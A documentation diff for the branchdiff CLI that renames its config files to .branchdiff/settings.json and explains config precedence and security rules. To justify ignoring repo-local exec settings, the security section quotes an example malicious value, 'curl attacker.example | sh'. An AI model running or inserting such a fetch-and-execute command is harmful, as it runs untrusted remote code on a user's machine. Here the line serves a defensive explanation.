@@ -12,8 +12,8 @@ There's a catch worth taking seriously before you reach for it: a config file th
 
 branchdiff reads defaults from up to two JSON files:
 
-- **`~/.branchdiff/config.json`** — global, applies to every repo on the machine.
-- **`.branchdiff.json`** — local, dropped in a repo's root (or wherever you launch `auto` from).
+- **`~/.branchdiff/settings.json`** — global, applies to every repo on the machine.
+- **`.branchdiff/settings.json`** — local, dropped in a repo's root (or wherever you launch `auto` from).
 
 Each file has the same top-level keys. `defaults` mirrors the root command's flags — the ones that control how a single diff view opens:
 
@@ -27,7 +27,7 @@ Each file has the same top-level keys. `defaults` mirrors the root command's fla
 }
 ```
 
-`auto` mirrors every flag `auto` itself accepts — including `tool`, shown below, which (see the exec/tool section further down) only actually takes effect from this global file, never from a repo's own `.branchdiff.json` (valid values now include `antigravity` — Google's Antigravity CLI — alongside claude, gemini, opencode, codex, cursor, and llm):
+`auto` mirrors every flag `auto` itself accepts — including `tool`, shown below, which (see the exec/tool section further down) only actually takes effect from this global file, never from a repo's own `.branchdiff/settings.json` (valid values now include `antigravity` — Google's Antigravity CLI — alongside claude, gemini, opencode, codex, cursor, and llm):
 
 ```json
 {
@@ -49,7 +49,7 @@ Each file has the same top-level keys. `defaults` mirrors the root command's fla
 
 `log` takes the same optional size value the `--log` flag does (`"10MB"`, anything from 100KB up), so a recording cap can become part of the policy instead of a flag you retype. A third section, `ui`, is one branchdiff maintains rather than one you edit — it remembers the diff file list's sort choice (path, change type, or lines changed) per machine, in the global file only.
 
-Drop the global file at `~/.branchdiff/config.json` and every repo on the machine inherits that policy — strictness level, which AI tool to drive, whether to push automatically — without a single flag on the command line. Now `branchdiff auto` alone does what the six-flag version used to do.
+Drop the global file at `~/.branchdiff/settings.json` and every repo on the machine inherits that policy — strictness level, which AI tool to drive, whether to push automatically — without a single flag on the command line. Now `branchdiff auto` alone does what the six-flag version used to do.
 
 ---
 
@@ -57,15 +57,15 @@ Drop the global file at `~/.branchdiff/config.json` and every repo on the machin
 
 The rule is short: **a flag you actually type always wins. After that, the more local file wins over the more global one.**
 
-For a single-repo run that's just two layers — CLI flag beats `.branchdiff.json` beats `~/.branchdiff/config.json`. For a multi-repo `auto` run there's a third layer in between: the launch directory's own `.branchdiff.json` (if you're running `auto` from a parent folder that isn't itself a repo) sits between global and each individual repo's file.
+For a single-repo run that's just two layers — CLI flag beats `.branchdiff/settings.json` beats `~/.branchdiff/settings.json`. For a multi-repo `auto` run there's a third layer in between: the launch directory's own `.branchdiff/settings.json` (if you're running `auto` from a parent folder that isn't itself a repo) sits between global and each individual repo's file.
 
 ```
-CLI flag  >  repo's own .branchdiff.json  >  launch-dir .branchdiff.json  >  ~/.branchdiff/config.json
+CLI flag  >  repo's own .branchdiff/settings.json  >  launch-dir .branchdiff/settings.json  >  ~/.branchdiff/settings.json
 ```
 
-Concrete example: global config sets `"approve": 1` (block only `[must-fix]`). Your `payments-api` repo is stricter — its own `.branchdiff.json` sets `"approve": 3`. Every other repo you maintain gets level 1, `payments-api` gets level 3, and if you ever run `auto --approve 5` by hand for a one-off audit, that beats both — for that invocation only.
+Concrete example: global config sets `"approve": 1` (block only `[must-fix]`). Your `payments-api` repo is stricter — its own `.branchdiff/settings.json` sets `"approve": 3`. Every other repo you maintain gets level 1, `payments-api` gets level 3, and if you ever run `auto --approve 5` by hand for a one-off audit, that beats both — for that invocation only.
 
-**One important exception to "per-repo config":** a handful of `auto` keys describe the *launch itself*, not any one repo's review — `repoPaths`, `repoConcurrency`, `keepServers`, `watch`, `forceSession`, and also `detach`/`yes`. These resolve **once**, before any repo is scanned, from CLI flag → launch-dir file → global file. A repo's own `.branchdiff.json` can't change how many repos run concurrently or whether the whole pass runs detached — those decisions are made before that repo's file is even read.
+**One important exception to "per-repo config":** a handful of `auto` keys describe the *launch itself*, not any one repo's review — `repoPaths`, `repoConcurrency`, `keepServers`, `watch`, `forceSession`, and also `detach`/`yes`. These resolve **once**, before any repo is scanned, from CLI flag → launch-dir file → global file. A repo's own `.branchdiff/settings.json` can't change how many repos run concurrently or whether the whole pass runs detached — those decisions are made before that repo's file is even read.
 
 ---
 
@@ -73,13 +73,13 @@ Concrete example: global config sets `"approve": 1` (block only `[must-fix]`). Y
 
 Here's the callout that matters most if you're going to lean on this system across repos you didn't write yourself.
 
-`auto.exec` and `auto.tool` — the settings that decide *what actually runs the review* — are honored only from the **global** config or a CLI flag. Never from a `.branchdiff.json`.
+`auto.exec` and `auto.tool` — the settings that decide *what actually runs the review* — are honored only from the **global** config or a CLI flag. Never from a `.branchdiff/settings.json`.
 
-The reason: `.branchdiff.json` can arrive in your working copy via `git clone`. If a `.branchdiff.json` in someone else's repo could set `exec`, that repo could ship `"exec": "curl attacker.example | sh"` and have it run on your machine the moment you pointed `auto` at it. Config files that travel with the repo do not get to choose the command that executes on your behalf — only config you control (global) or type yourself (CLI) does.
+The reason: `.branchdiff/settings.json` can arrive in your working copy via `git clone`. If a `.branchdiff/settings.json` in someone else's repo could set `exec`, that repo could ship `"exec": "curl attacker.example | sh"` and have it run on your machine the moment you pointed `auto` at it. Config files that travel with the repo do not get to choose the command that executes on your behalf — only config you control (global) or type yourself (CLI) does.
 
-`yes` gets a related rule, for a parallel reason. It pre-answers the "review these discovered repos unattended?" prompt — and that prompt exists specifically to stop a repo from silently including itself in an unattended run. So a *discovered* repo's own `.branchdiff.json` can never set `yes`; only your own launch-dir or global config can.
+`yes` gets a related rule, for a parallel reason. It pre-answers the "review these discovered repos unattended?" prompt — and that prompt exists specifically to stop a repo from silently including itself in an unattended run. So a *discovered* repo's own `.branchdiff/settings.json` can never set `yes`; only your own launch-dir or global config can.
 
-Everything else in `auto` — `resolve`, `approve`, `maxFiles`, `notify`, `worktree`, and the rest — is fair game per repo, because none of it can execute arbitrary code or bypass a consent gate. A `.branchdiff.json` can make its own repo's reviews stricter or looser. It cannot make branchdiff run something it wasn't told to run globally, and it cannot vouch for its own repo being safe to scan.
+Everything else in `auto` — `resolve`, `approve`, `maxFiles`, `notify`, `worktree`, and the rest — is fair game per repo, because none of it can execute arbitrary code or bypass a consent gate. A `.branchdiff/settings.json` can make its own repo's reviews stricter or looser. It cannot make branchdiff run something it wasn't told to run globally, and it cannot vouch for its own repo being safe to scan.
 
 ---
 
@@ -98,7 +98,7 @@ branchdiff config sample
 branchdiff config sample --global
 ```
 
-scaffolds a starter file — a handful of commonly-useful keys, not every possible flag — at `.branchdiff.json` or, with `--global`, at `~/.branchdiff/config.json`. It refuses to overwrite a file that already exists unless you pass `--force`, so running it a second time by habit doesn't clobber a config you've since hand-edited.
+scaffolds a starter file — a handful of commonly-useful keys, not every possible flag — at `.branchdiff/settings.json` or, with `--global`, at `~/.branchdiff/settings.json`. It refuses to overwrite a file that already exists unless you pass `--force`, so running it a second time by habit doesn't clobber a config you've since hand-edited.
 
 For when that curated set isn't enough, use `config sample --full`: it writes *every* key that has a fixed built-in default, grouped under the correct `defaults`/`auto`/`ui` section, instead of the starter handful. Keys that have no fixed default (`maxFiles`, `base`, `skillName`, …) aren't written into the JSON — but they're listed by name in a note beneath it, so you know they exist and can add them yourself when a repo actually needs them.
 
@@ -112,7 +112,7 @@ Two failure modes, handled differently on purpose:
 | Bad per-repo config, multi-repo `auto` run | Only that one repo is skipped; the rest of the pass proceeds |
 | Bad global or launch-dir config, multi-repo `auto` run | Stops the whole run before it starts |
 
-That last row is the one to remember: a typo in one repo's `.branchdiff.json` costs you one repo for that cycle, not the whole morning's review pass.
+That last row is the one to remember: a typo in one repo's `.branchdiff/settings.json` costs you one repo for that cycle, not the whole morning's review pass.
 
 ---
 
@@ -163,7 +163,7 @@ And the exit code tells a script what happened without parsing that report: `0` 
 
 ![Auto push retry flow: a review pass posts comments locally, then a failed push to the PR is retried on the next cycle as a publish-only step, with no re-review and the existing verdict comment reused](../../../assets/B-21/auto-push-retry.png)
 
-`prune-worktrees` picked up two changes worth knowing before you cron it. It now stops the session server running on a `.worktrees/pr-*` checkout before removing that worktree — one you're keeping for uncommitted changes keeps its session alive, same as before. And it gained its own scheduling, `prune-worktrees cron add/list/remove/removeall`, the same shape as `auto cron` (with `removeall` asking `(y/N)` first, `--force` to skip), with its schedules showing up alongside `auto`'s in the Stats dashboard.
+`prune-worktrees` picked up two changes worth knowing before you cron it. It now stops the session server running on a `.branchdiff/worktrees/pr-*` checkout before removing that worktree — one you're keeping for uncommitted changes keeps its session alive, same as before. And it gained its own scheduling, `prune-worktrees cron add/list/remove/removeall`, the same shape as `auto cron` (with `removeall` asking `(y/N)` first, `--force` to skip), with its schedules showing up alongside `auto`'s in the Stats dashboard.
 
 ---
 
@@ -212,7 +212,7 @@ Scope is your tracked repos — the ones you have run `branchdiff` in, surfaced 
 
 **`--repo-concurrency` and `--keep-servers` trade speed for local resource use.** Scanning ten repos at concurrency 4 is faster than one at a time, but it's also ten repos' worth of git operations and session servers competing for the same machine. Start conservative on a laptop.
 
-**The unattended-discovery prompt is a speed bump, not a security boundary.** It stops you from accidentally reviewing a repo you forgot was in that folder. It does not vet the repo's contents — a malicious `.branchdiff.json` still can't run `exec`, but the repo's actual code is whatever it is, same as any clone.
+**The unattended-discovery prompt is a speed bump, not a security boundary.** It stops you from accidentally reviewing a repo you forgot was in that folder. It does not vet the repo's contents — a malicious `.branchdiff/settings.json` still can't run `exec`, but the repo's actual code is whatever it is, same as any clone.
 
 **A skipped repo in a multi-repo report is easy to miss if you don't read the report.** Exit code `2` tells a script something went wrong; it doesn't tell you *what* without reading the printed grouping. Pipe the report somewhere you'll actually see it if you're running this unattended.
 
@@ -234,7 +234,7 @@ npm install -g @encryptioner/branchdiff
 # or: brew tap encryptioner/branchdiff https://github.com/encryptioner/branchdiff-releases \
 #          && brew install branchdiff
 
-branchdiff config sample --global        # scaffold ~/.branchdiff/config.json
+branchdiff config sample --global        # scaffold ~/.branchdiff/settings.json
 # edit it: set your default tool, approve level, notify, etc.
 branchdiff config                        # confirm what's actually in effect
 
